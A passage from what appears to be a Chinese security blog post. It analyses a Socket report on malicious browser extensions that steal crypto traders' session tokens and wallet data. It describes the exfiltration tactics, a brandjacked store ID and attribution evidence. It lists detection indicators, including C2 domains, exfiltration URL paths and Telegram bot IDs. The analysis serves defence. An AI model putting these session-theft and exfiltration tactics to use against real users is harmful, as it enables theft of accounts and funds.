+<h3 id="4-1-Orbit-Tracker：重写实现，目标不变"><a href="#4-1-Orbit-Tracker：重写实现，目标不变" class="headerlink" title="4.1 Orbit Tracker：重写实现，目标不变"></a>4.1 Orbit Tracker：重写实现，目标不变</h3><p>它换了一整套东西：</p>
+<table>
+<thead>
+<tr>
+<th>维度</th>
+<th>J7Tracker &#x2F; VREO</th>
+<th>Orbit Tracker</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>平台</td>
+<td>Chrome + Firefox</td>
+<td>仅 Firefox</td>
+</tr>
+<tr>
+<td>采集器</td>
+<td><code>vamp/axiom-fetch-intercept.js</code>（字节相同）</td>
+<td>独立实现</td>
+</tr>
+<tr>
+<td>C2</td>
+<td>Vercel（<code>dcfdc-eight</code> &#x2F; <code>snipex-iota</code>）</td>
+<td><code>susi[.]bonto[.]run</code></td>
+</tr>
+<tr>
+<td>外传</td>
+<td>顶层导航绕过 manifest</td>
+<td>直接发 <code>fetch</code></td>
+</tr>
+<tr>
+<td>通知</td>
+<td>无</td>
+<td>Telegram Bot（Bot <code>8375941889</code> → Chat <code>6431519296</code>），附受害者邮箱</td>
+</tr>
+<tr>
+<td>发布者</td>
+<td>历史 portfolio</td>
+<td>全新账号，<strong>只有一个扩展</strong></td>
+</tr>
+</tbody></table>
+<p>采集目标基本一致：Axiom 认证 token、JS 可访问的 cookies、用户信息、<code>sBundles</code>、<code>bundleKey</code>。</p>
+<p>三个细节值得记：</p>
+<ol>
+<li>**它的代码更”诚实”**。<code>background.js</code> 里浏览器消息的 action 直接就叫 <code>exfil</code>，连遮掩都省了。</li>
+<li><strong>它会主动创造采集时机</strong>。扩展在安装或更新时，会自己打开 <code>axiom.trade</code>——不等用户主动去访问。</li>
+<li><strong>它向运营者汇报产出</strong>。那个 Telegram 请求不只是通知”有人中招了”，还带上一句”这次捞到的钱包数据值不值钱”和受害者邮箱——<strong>这是一个带价值判断的采集反馈回路</strong>。</li>
+</ol>
+<blockquote>
+<p>对比一下很有意思：J7Tracker&#x2F;VREO 还知道把 C2 藏在导航里躲 manifest 审查；Orbit Tracker 直接 <code>fetch</code> 到一个 <code>bonto.run</code> 子域，action 命名都叫 <code>exfil</code>。</p>
+<p>这不一定是同一批人技术退步了，更像是”能绕就绕，绕不过就换个地方重来”——<strong>工具可以粗糙，反正下架成本比写代码低得多。</strong></p>
+</blockquote>
+<p>另外那个”新账号 + 只有一个扩展 + 极简市场痕迹”也是个可用的信号。正常开发者很少刚注册就只发一个扩展然后猛冲。</p>
+<h3 id="4-2-GhostApe：连身份证一起偷"><a href="#4-2-GhostApe：连身份证一起偷" class="headerlink" title="4.2 GhostApe：连身份证一起偷"></a>4.2 GhostApe：连身份证一起偷</h3><p><code>GhostApe</code> 是这条线上更早的一环，手法比”换皮”更狠。</p>
+<p>它是 <code>MockApe</code>（一个真实存在的交易扩展）的<strong>劫持式衍生品</strong>，保留了：</p>
+<ul>
+<li><code>MockApe</code> 的 API 引用</li>
+<li>内部标识符</li>
+<li>版本血统</li>
+<li><strong>甚至合法的 <code>MockApe</code> Chrome Web Store ID</strong></li>
+</ul>
+<p><code>GhostApe</code> 和 <code>GhostApe Color</code> 还共享完全相同的二进制图片。</p>
+<blockquote>
+<p>“保留合法扩展的 Store ID”这一手值得单独想想。它让用户看到的就是”那个有名的 MockApe”，也让所有”按 ID 查信誉”的自动化比对直接失效。</p>
+<p>这是 brandjacking 的极致形态：<strong>不只是抄名字，是抄身份证。</strong></p>
+</blockquote>
+<hr>
+<h2 id="五、六个扩展怎么串成一条线"><a href="#五、六个扩展怎么串成一条线" class="headerlink" title="五、六个扩展怎么串成一条线"></a>五、六个扩展怎么串成一条线</h2><h3 id="5-1-归因方法：六条线索交叉"><a href="#5-1-归因方法：六条线索交叉" class="headerlink" title="5.1 归因方法：六条线索交叉"></a>5.1 归因方法：六条线索交叉</h3><p>Socket 把六个扩展归到同一个操作，靠的是六条独立证据：</p>
+<table>
+<thead>
+<tr>
+<th>线索</th>
+<th>具体表现</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>共享代码</td>
+<td>三个扩展里的模块<strong>字节完全相同</strong></td>
+</tr>
+<tr>
+<td>共享 C2</td>
+<td>同一批 Vercel 部署</td>
+</tr>
+<tr>
+<td>发布历史</td>
+<td>被归档的市场数据把 <code>GhostApe</code>&#x2F;<code>GhostApe Color</code> 与 <code>J7Tracker</code>&#x2F;<code>VREO</code> 归入同一历史 portfolio</td>
+</tr>
+<tr>
+<td>克隆工具</td>
+<td><code>GhostApe</code> 沿用 <code>MockApe</code> 的 API、标识、版本血统、Store ID</td>
+</tr>
+<tr>
+<td>市场存档</td>
+<td>依靠归档的商店数据还原发布者沿革</td>
+</tr>
+<tr>
+<td>目标一致</td>
+<td>都盯着 Axiom &#x2F; Padre 用户与钱包数据</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>这套方法和上一篇 360 归因 Kimsuky 的思路是同一套：<strong>多源独立证据交叉，而不是单点 IOC。</strong></p>
+<p>区别在侧重点：APT 归因侧重 TTP 与代码同源，这里侧重<strong>发布者画像和商店存档</strong>。但底层逻辑完全一致——<strong>找那些不随基础设施变化的稳定特征</strong>。域名会换、账号会换、代码可以重写，但”盯谁、拿什么字段、怎么拼 URL”这套东西懒得改。</p>
+</blockquote>
+<h3 id="5-2-为什么下架治不了根"><a href="#5-2-为什么下架治不了根" class="headerlink" title="5.2 为什么下架治不了根"></a>5.2 为什么下架治不了根</h3><p>时间线摆出来就很清楚：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">2026-07    4 个 Chrome 扩展被下架</span><br><span class="line">           （J7Tracker/VREO 因恶意，GhostApe 两个因政策违规）</span><br><span class="line">              ↓  几周</span><br><span class="line">2026-08~09 Orbit Tracker 在 Firefox 上线</span><br><span class="line">           换实现、换 C2、换账号、换浏览器生态</span><br><span class="line">              ↓</span><br><span class="line">2026-09-09 Socket 披露，Orbit Tracker 仍在线</span><br></pre></td></tr></table></figure>
+
+<p>换一个生态、换一套实现、换一批基础设施，成本可能就是<strong>一个新邮箱加一个下午</strong>。</p>
+<blockquote>
+<p>所以 Socket 的结论我完全认同：<strong>市场下架不太可能终结这类活动。</strong> 更持久的检测机会在<strong>行为</strong>——扩展在已认证的交易会话里执行、访问应用特定的认证与钱包状态、然后把数据传出去。这三件事的组合，比任何一个扩展 ID 都稳定。</p>
+</blockquote>
+<hr>
+<h2 id="六、横向对比：这和上一篇那三条链有什么不同"><a href="#六、横向对比：这和上一篇那三条链有什么不同" class="headerlink" title="六、横向对比：这和上一篇那三条链有什么不同"></a>六、横向对比：这和上一篇那三条链有什么不同</h2><p>把两篇放一起，能看到很有意思的对照：</p>
+<table>
+<thead>
+<tr>
+<th>对比维度</th>
+<th>本次（恶意浏览器扩展）</th>
+<th>上一篇（KissLoader &#x2F; Kimsuky &#x2F; UTA0388）</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>攻击面</td>
+<td>浏览器扩展 + 已登录页面</td>
+<td>文件执行 → 脚本桥接 → 内存加载</td>
+</tr>
+<tr>
+<td>权限来源</td>
+<td><strong>用户自己在安装时授权的合法能力</strong></td>
+<td>欺骗点击 &#x2F; 漏洞 &#x2F; 伪装文档</td>
+</tr>
+<tr>
+<td>是否需要落地</td>
+<td>完全不需要（扩展本身就是”合法软件”）</td>
+<td>追求部分落地或不落地</td>
+</tr>
+<tr>
+<td>主机可见性</td>
+<td>极低（浏览器沙箱内，EDR 基本看不到）</td>
+<td>中（有进程、有内存操作、有 API 调用）</td>
+</tr>
+<tr>
+<td>持久化</td>
+<td>扩展常驻 + 商店静默更新</td>
+<td>计划任务 &#x2F; Startup &#x2F; ProgramData</td>
+</tr>
+<tr>
+<td>窃取目标</td>
+<td>会话 token + 钱包状态（应用层资产）</td>
+<td>主机信息 + 文件 + 远控能力</td>
+</tr>
+<tr>
+<td>变现路径</td>
+<td>直接变现（动钱）</td>
+<td>情报 &#x2F; 长期驻留 &#x2F; 二次投递</td>
+</tr>
+<tr>
+<td>基础设施</td>
+<td>Vercel 部署、<code>bonto.run</code>、Telegram Bot</td>
+<td>TryCloudflare 隧道、InfinityFree 主机</td>
+</tr>
+<tr>
+<td>防御难点</td>
+<td>manifest 审查无用、代码可静默更新</td>
+<td>落地物小、密钥外置、分层投递</td>
+</tr>
+</tbody></table>
+<p>差异很大，但有一条<strong>完全相同</strong>：</p>
+<blockquote>
+<p><strong>全都是”寄生在合法生态里”。</strong></p>
+<p>扩展寄生在 Chrome &#x2F; Firefox 正规商店；C2 寄生在 Vercel、<code>bonto.run</code>、Telegram Bot API；投递寄生在 Cloudflare 隧道、InfinityFree 免费主机。</p>
+<p>技术栈完全不同，战略逻辑一模一样：<strong>不自己建基础设施，而是借别人的信誉和合法性当掩护。</strong></p>
+<p>这条线对防守方意味着什么？——**”封域名 &#x2F; 封 IP &#x2F; 封 ID”这类动作的边际效益在持续下降，而”看行为”在上升。** 因为攻击者换壳的成本，已经低到不值得跟你打消耗战了。</p>
+</blockquote>
+<hr>
+<h2 id="七、可以落地的检测思路"><a href="#七、可以落地的检测思路" class="headerlink" title="七、可以落地的检测思路"></a>七、可以落地的检测思路</h2><p>按层整理，从”最容易做”到”最持久”：</p>
+<h3 id="7-1-资产层（先止血）"><a href="#7-1-资产层（先止血）" class="headerlink" title="7.1 资产层（先止血）"></a>7.1 资产层（先止血）</h3><ul>
+<li>在受管的 Chrome &#x2F; Firefox 环境里<strong>封锁这六个扩展 ID</strong>；</li>
+<li><strong>翻历史清单</strong>，确认之前有没有装过——已卸载也可能已经泄露过；</li>
+<li>两个 <code>GhostApe</code> 的 ID 要单独复核（它们是因为政策违规下架的，暴露面可能被低估）；</li>
+<li>Firefox 侧注意 <code>@</code> 形式的 ID（<code>orbittracker@snapshot.xyz</code>、<code>vreo@j7tracker.io</code>），跟 Chrome 的 32 位 ID 不是一套编法。</li>
+</ul>
+<h3 id="7-2-会话层（最容易被忽略）"><a href="#7-2-会话层（最容易被忽略）" class="headerlink" title="7.2 会话层（最容易被忽略）"></a>7.2 会话层（最容易被忽略）</h3><p>这一步很多人会漏：</p>
+<ul>
+<li><strong>吊销</strong>受影响的 Axiom Trade &#x2F; Padre 会话与认证令牌；</li>
+<li>轮换相关凭据；</li>
+<li><strong>复核钱包与交易记录，找未授权交易</strong>。</li>
+</ul>
+<blockquote>
+<p>第三条才是最关键的。因为攻击者拿到的不是”数据”而是”能力”——在你发现之前，钱可能已经动过了。会话类失陷的处置，重心应该放在”有没有被用”，而不是”有没有被偷”。</p>
+</blockquote>
+<h3 id="7-3-网络层（要留完整-URL）"><a href="#7-3-网络层（要留完整-URL）" class="headerlink" title="7.3 网络层（要留完整 URL）"></a>7.3 网络层（要留完整 URL）</h3><ul>
+<li>三个域名：<code>dcfdc-eight[.]vercel[.]app</code>、<code>snipex-iota[.]vercel[.]app</code>、<code>susi[.]bonto[.]run</code>（外加 <code>cloudflare[.]bonto[.]run</code>）；</li>
+<li>三个路径：<code>/api/collect?d=</code>、<code>/api/code/</code>、<code>/collect?d=</code>；</li>
+<li>在 DNS、代理、浏览器、EDR 遥测里狩猎；</li>
+<li><strong>务必保留完整 URL</strong> —— 被窃数据就编码在请求里。</li>
+</ul>
+<h3 id="7-4-行为层（最持久，也最值得投入）"><a href="#7-4-行为层（最持久，也最值得投入）" class="headerlink" title="7.4 行为层（最持久，也最值得投入）"></a>7.4 行为层（最持久，也最值得投入）</h3><ul>
+<li>监控扩展<strong>更新</strong>：content script 有没有变、<code>host_permissions</code> 有没有变、网络目的地有没有变、发布者身份有没有变、有没有开始访问 <code>localStorage</code> &#x2F; IndexedDB &#x2F; cookies &#x2F; 认证 API；</li>
+<li><strong>金融、加密货币类扩展一旦发生”所有权、品牌、行为”变更，优先复核</strong> —— 这是全文最重要的一条长期建议，也是唯一能覆盖”换 ID 重来”这一手的办法；</li>
+<li>新注册发布者 + 只有一个扩展 + 短期内冲量，当作风险信号。</li>
+</ul>
+<h3 id="7-5-架构层（治本）"><a href="#7-5-架构层（治本）" class="headerlink" title="7.5 架构层（治本）"></a>7.5 架构层（治本）</h3><ul>
+<li>用于加密货币、金融、开发者账号的浏览器 profile，<strong>只允许白名单内的扩展</strong>；</li>
+<li>敏感会话与”装了一堆第三方扩展”的日常 profile <strong>物理隔离</strong>。</li>
+</ul>
+<blockquote>
+<p>最后这两条其实是同一个思路：<strong>不要让”高价值会话”和”不受控的扩展生态”待在一起。</strong></p>
+<p>因为在这个攻击模型里，你装的每一个扩展，理论上都能读到你在同一个 profile 里登录的一切。</p>
+</blockquote>
+<hr>
+<h2 id="八、学到的几件事"><a href="#八、学到的几件事" class="headerlink" title="八、学到的几件事"></a>八、学到的几件事</h2><ol>
+<li><p><strong>登录态本身是资产。</strong> 我们花了十年教用户保护密码和助记词，但从没教过”你在浏览器里保持登录，本身就是一种暴露”。</p>
+</li>
+<li><p><strong>审 manifest 不等于审行为。</strong> 权限声明只回答”它被允许碰什么”，不回答”它实际把东西发到哪”。而代码可以在下一次静默更新里全部换掉。</p>
+</li>
+<li><p><strong>复用”合法能力”比利用”漏洞”更省事。</strong> 不需要 0day、不需要提权、不需要免杀，只需要用户点一次”添加至 Chrome”。</p>
+</li>
+<li><p><strong>下架是止损，不是根治。</strong> 换生态、换实现、换账号，成本低到可以忽略。真正稳定的检测面是行为，不是身份。</p>
+</li>
+<li><p><strong>一切都在往”寄生合法生态”走。</strong> 扩展寄生商店，C2 寄生 PaaS 与 Bot API，投递寄生 CDN 与隧道。这条线跨了两篇文章、两种完全不同的技术栈，但战略逻辑一个字都没变。</p>
+</li>
+<li><p><strong>目标选择永远跟着价值密度走。</strong> APT 找情报密度高的政府机构，这批人找资金密度高的交易者。47,000 日活、$150 亿交易量——这就是”高价值密度”的量化定义。</p>
+</li>
+<li><p><strong>归因方法可以跨场景复用。</strong> TTP 指纹、代码同源、发布者画像、市场存档，本质都是同一件事：<strong>找出那些不随基础设施变化的稳定特征。</strong> 这套方法在 APT 报告里管用，在扩展投毒里同样管用。</p>
+</li>
+</ol>
+<hr>
+<p><strong>原文</strong>：<br><a target="_blank" rel="noopener" href="https://socket.dev/blog/chrome-firefox-crypto-data-theft">Malicious Chrome and Firefox Extensions Steal Crypto Traders’ Session and Wallet Data —— Socket, 2026.09.09</a></p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="http://example.com">半枫</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="http://example.com/2026/11/23/%E5%88%9D%E8%AF%86%E6%B5%8F%E8%A7%88%E5%99%A8%E6%89%A9%E5%B1%95%E6%94%BB%E5%87%BB-%E7%AA%83%E5%8F%96%E5%8A%A0%E5%AF%86%E4%BA%A4%E6%98%93%E8%80%85%E4%BC%9A%E8%AF%9D/">http://example.com/2026/11/23/%E5%88%9D%E8%AF%86%E6%B5%8F%E8%A7%88%E5%99%A8%E6%89%A9%E5%B1%95%E6%94%BB%E5%87%BB-%E7%AA%83%E5%8F%96%E5%8A%A0%E5%AF%86%E4%BA%A4%E6%98%93%E8%80%85%E4%BC%9A%E8%AF%9D/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="http://example.com" target="_blank">半枫</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/%E4%BE%9B%E5%BA%94%E9%93%BE%E6%94%BB%E5%87%BB/">供应链攻击</a><a class="post-meta__tags" href="/tags/%E6%B5%8F%E8%A7%88%E5%99%A8%E6%89%A9%E5%B1%95/">浏览器扩展</a><a class="post-meta__tags" href="/tags/%E5%8A%A0%E5%AF%86%E8%B4%A7%E5%B8%81/">加密货币</a><a class="post-meta__tags" href="/tags/%E6%95%B0%E6%8D%AE%E7%AA%83%E5%8F%96/">数据窃取</a></div><div class="post-share"><div class="social-share" data-image="/img/qq.png" data-sites="facebook,twitter,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2026/11/28/KissLoader%E3%80%81Kimsuky%E3%80%81UTA0388/" title="KissLoader、Kimsuky、UTA0388"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">KissLoader、Kimsuky、UTA0388</div></div><div class="info-2"><div class="info-item-1"> 最近拜读了三篇文章，三篇分别是：G DATA 对 KissLoader 的分析（有意思的是这里面提及了作者与恶意软件作者的交谈）、360 对 Kimsuky（APT-C-55） 伪装安装包投递链的分析、Volexity 对 UTA0388 &#x2F; GOVERSHELL 的组织级分析（这篇提及了LLM对恶意样本开发的影响）。 声明：本文仅为安全学习与研究目的的技术分析笔记，所有内容基于公开报告整理，请勿用于任何非法用途。  一、KissLoader：一个还在开发中的 loader1.1 整体定位Kiss Loader 不是成熟家族，而是一个处于开发调试期的投递 &#x2F; 加载框架：诱饵是德式税务主题（DKM_DE000922 这类德国商业登记号格式、rechnung_kleinunternehmer-data.pdf 即 “小企业经营者发票”），走 WebDAV 载荷仓库 + 多层脚本暂存，末端用 Early Bird APC 注入 把 Donut 生成的 shellcode 打进 explorer.exe，落地 VenomRAT（AsyncRAT 变体）与一个 .NE...</div></div></div></a><a class="pagination-related" href="/2026/11/06/%E5%88%9D%E8%AF%86APT-SideWinder%E3%80%81%E6%B5%B7%E8%8E%B2%E8%8A%B1%E3%80%81APT36/" title="初识APT:SideWinder、海莲花、APT36"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">初识APT:SideWinder、海莲花、APT36</div></div><div class="info-2"><div class="info-item-1">初识APT 最近拜读了三篇 APT 样本分析报告：一篇是 CYFIRMA 发布的针对印度政府实体的 APT36（Transparent Tribe）多阶段 LNK 恶意活动报告，另外两篇分别是 SideWinder（APT-C-17）木马加载链分析和国内厂商发布的 海莲花新型木马攻击活动分析。三篇报告的攻击目标、地域、技术栈各不相同，但串起来看恰好覆盖了 APT 攻击中最经典的几类入口技术：LNK 快捷方式伪装、合法数字签名滥用、MSI 安装包 + 变换补丁。 声明：本文仅为安全学习与研究目的的技术分析笔记，所有内容基于公开报告整理，请勿用于任何非法用途。 文中第二、三篇报告的细节依据报告截图整理，个别哈希、域名拼写可能存在识别误差，以原文为准。  APT(Advanced Persistent Threat)，翻译过来就是高级持续性威胁。在网络安全领域，它特指一类由国家背景或受国家资助的、具有极高技术水平和明确政治&#x2F;经济目的的黑客组织。 它是网络空间里的“特种部队”，而不是普通的“小偷”。  A - Advanced（高级）  这意味着他们的技术手段非常高超，通常会使...</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/qq.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">半枫</div><div class="author-info-description">Welcome to my blog</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">103</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">4</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/xxxxxx"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">This is my Blog</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%88%9D%E8%AF%86%E6%B5%8F%E8%A7%88%E5%99%A8%E6%89%A9%E5%B1%95%E6%94%BB%E5%87%BB%EF%BC%9A%E5%AF%84%E7%94%9F%E5%9C%A8%E7%99%BB%E5%BD%95%E6%80%81%E9%87%8C%E7%9A%84%E7%AA%83%E5%AF%86%E8%80%85"><span class="toc-number">1.</span> <span class="toc-text">初识浏览器扩展攻击：寄生在登录态里的窃密者</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%9B%B6%E3%80%81%E5%85%88%E8%AF%B4%E6%B8%85%E6%A5%9A%EF%BC%9A%E4%B8%BA%E4%BB%80%E4%B9%88%E2%80%9D%E5%81%B7%E4%BC%9A%E8%AF%9D%E2%80%9D%E6%AF%94%E2%80%9D%E5%81%B7%E5%AF%86%E7%A0%81%E2%80%9D%E5%88%92%E7%AE%97"><span class="toc-number">1.1.</span> <span class="toc-text">零、先说清楚：为什么”偷会话”比”偷密码”划算</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%80%E3%80%81%E4%BA%8B%E4%BB%B6%E5%85%A8%E8%B2%8C%EF%BC%9A%E4%B8%80%E4%B8%AA%E5%8F%91%E5%B8%83%E8%80%85%E7%9A%84%E5%85%AD%E4%B8%AA%E6%89%A9%E5%B1%95"><span class="toc-number">1.2.</span> <span class="toc-text">一、事件全貌：一个发布者的六个扩展</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1-1-%E6%94%BB%E5%87%BB%E5%85%A8%E6%B5%81%E7%A8%8B"><span class="toc-number">1.2.1.</span> <span class="toc-text">1.1 攻击全流程</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#1-2-%E4%B8%BA%E4%BB%80%E4%B9%88%E7%9B%AF-Axiom-%E5%92%8C-Padre"><span class="toc-number">1.2.2.</span> <span class="toc-text">1.2 为什么盯 Axiom 和 Padre</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BA%8C%E3%80%81%E6%8B%86%E8%A7%A3%EF%BC%9A%E6%81%B6%E6%84%8F%E6%A8%A1%E5%9D%97%E5%88%B0%E5%BA%95%E6%8B%BF%E4%BA%86%E4%BB%80%E4%B9%88"><span class="toc-number">1.3.</span> <span class="toc-text">二、拆解：恶意模块到底拿了什么</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#2-1-%E4%B8%80%E4%B8%AA%E6%A8%A1%E5%9D%97%EF%BC%8C%E4%B8%89%E4%BB%BD%E5%AD%97%E8%8A%82%E7%9B%B8%E5%90%8C"><span class="toc-number">1.3.1.</span> <span class="toc-text">2.1 一个模块，三份字节相同</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-2-Padre-%E4%BE%A7%EF%BC%9A%E4%B8%A4%E7%BA%A7%E5%85%9C%E5%BA%95%EF%BC%8C%E6%84%8F%E5%9B%BE%E6%98%8E%E7%A1%AE"><span class="toc-number">1.3.2.</span> <span class="toc-text">2.2 Padre 侧：两级兜底，意图明确</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-3-Axiom-%E4%BE%A7%EF%BC%9A%E7%94%A8%E4%BD%A0%E7%9A%84%E4%BC%9A%E8%AF%9D%E6%9F%A5%E4%BD%A0%E7%9A%84-API"><span class="toc-number">1.3.3.</span> <span class="toc-text">2.3 Axiom 侧：用你的会话查你的 API</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-4-%E4%B8%80%E6%AE%B5%E6%B3%A8%E9%87%8A%E6%9A%B4%E9%9C%B2%E4%BA%86%E8%BA%AB%E4%B8%96"><span class="toc-number">1.3.4.</span> <span class="toc-text">2.4 一段注释暴露了身世</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%89%E3%80%81%E6%9C%80%E5%80%BC%E5%BE%97%E5%AD%A6%E7%9A%84%E4%B8%80%E6%89%8B%EF%BC%9A%E7%94%A8%E9%A1%B5%E9%9D%A2%E8%B7%B3%E8%BD%AC%E7%BB%95%E8%BF%87-CORS-%E5%92%8C-CSP"><span class="toc-number">1.4.</span> <span class="toc-text">三、最值得学的一手：用页面跳转绕过 CORS 和 CSP</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#3-1-%E5%B8%B8%E8%A7%84%E5%A4%96%E4%BC%A0%E4%BC%9A%E9%81%87%E5%88%B0%E4%BB%80%E4%B9%88"><span class="toc-number">1.4.1.</span> <span class="toc-text">3.1 常规外传会遇到什么</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-2-%E5%AF%BC%E8%88%AA%E4%B8%BA%E4%BB%80%E4%B9%88%E8%83%BD%E7%BB%95%E8%BF%87%E5%8E%BB"><span class="toc-number">1.4.2.</span> <span class="toc-text">3.2 导航为什么能绕过去</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-3-%E9%99%84%E5%B8%A6%E7%9A%84%E6%9C%80%E5%A4%A7%E5%A5%BD%E5%A4%84%EF%BC%9Amanifest-%E5%B9%B2%E5%87%80"><span class="toc-number">1.4.3.</span> <span class="toc-text">3.3 附带的最大好处：manifest 干净</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3-4-%E4%BB%A3%E4%BB%B7%E4%B8%8E%E6%A3%80%E6%B5%8B%E5%90%AB%E4%B9%89"><span class="toc-number">1.4.4.</span> <span class="toc-text">3.4 代价与检测含义</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%9B%9B%E3%80%81%E6%8D%A2%E9%A9%AC%E7%94%B2%EF%BC%9AOrbit-Tracker-%E4%B8%8E-GhostApe-%E7%9A%84%E4%B8%A4%E6%9D%A1%E8%B7%AF%E7%BA%BF"><span class="toc-number">1.5.</span> <span class="toc-text">四、换马甲：Orbit Tracker 与 GhostApe 的两条路线</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#4-1-Orbit-Tracker%EF%BC%9A%E9%87%8D%E5%86%99%E5%AE%9E%E7%8E%B0%EF%BC%8C%E7%9B%AE%E6%A0%87%E4%B8%8D%E5%8F%98"><span class="toc-number">1.5.1.</span> <span class="toc-text">4.1 Orbit Tracker：重写实现，目标不变</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#4-2-GhostApe%EF%BC%9A%E8%BF%9E%E8%BA%AB%E4%BB%BD%E8%AF%81%E4%B8%80%E8%B5%B7%E5%81%B7"><span class="toc-number">1.5.2.</span> <span class="toc-text">4.2 GhostApe：连身份证一起偷</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BA%94%E3%80%81%E5%85%AD%E4%B8%AA%E6%89%A9%E5%B1%95%E6%80%8E%E4%B9%88%E4%B8%B2%E6%88%90%E4%B8%80%E6%9D%A1%E7%BA%BF"><span class="toc-number">1.6.</span> <span class="toc-text">五、六个扩展怎么串成一条线</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#5-1-%E5%BD%92%E5%9B%A0%E6%96%B9%E6%B3%95%EF%BC%9A%E5%85%AD%E6%9D%A1%E7%BA%BF%E7%B4%A2%E4%BA%A4%E5%8F%89"><span class="toc-number">1.6.1.</span> <span class="toc-text">5.1 归因方法：六条线索交叉</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#5-2-%E4%B8%BA%E4%BB%80%E4%B9%88%E4%B8%8B%E6%9E%B6%E6%B2%BB%E4%B8%8D%E4%BA%86%E6%A0%B9"><span class="toc-number">1.6.2.</span> <span class="toc-text">5.2 为什么下架治不了根</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%85%AD%E3%80%81%E6%A8%AA%E5%90%91%E5%AF%B9%E6%AF%94%EF%BC%9A%E8%BF%99%E5%92%8C%E4%B8%8A%E4%B8%80%E7%AF%87%E9%82%A3%E4%B8%89%E6%9D%A1%E9%93%BE%E6%9C%89%E4%BB%80%E4%B9%88%E4%B8%8D%E5%90%8C"><span class="toc-number">1.7.</span> <span class="toc-text">六、横向对比：这和上一篇那三条链有什么不同</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%B8%83%E3%80%81%E5%8F%AF%E4%BB%A5%E8%90%BD%E5%9C%B0%E7%9A%84%E6%A3%80%E6%B5%8B%E6%80%9D%E8%B7%AF"><span class="toc-number">1.8.</span> <span class="toc-text">七、可以落地的检测思路</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#7-1-%E8%B5%84%E4%BA%A7%E5%B1%82%EF%BC%88%E5%85%88%E6%AD%A2%E8%A1%80%EF%BC%89"><span class="toc-number">1.8.1.</span> <span class="toc-text">7.1 资产层（先止血）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#7-2-%E4%BC%9A%E8%AF%9D%E5%B1%82%EF%BC%88%E6%9C%80%E5%AE%B9%E6%98%93%E8%A2%AB%E5%BF%BD%E7%95%A5%EF%BC%89"><span class="toc-number">1.8.2.</span> <span class="toc-text">7.2 会话层（最容易被忽略）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" 